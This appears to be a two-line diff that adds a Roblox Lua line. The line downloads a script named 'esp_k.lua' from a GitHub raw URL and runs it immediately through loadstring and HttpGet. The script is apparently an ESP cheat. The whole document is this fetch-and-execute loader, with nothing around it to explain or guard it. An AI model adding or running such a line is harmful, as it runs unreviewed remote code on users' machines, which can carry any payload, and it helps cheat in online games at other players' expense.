@@ -1,0 +1,2 @@
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Resxffer/7rqxy/main/esp_k.lua"))()
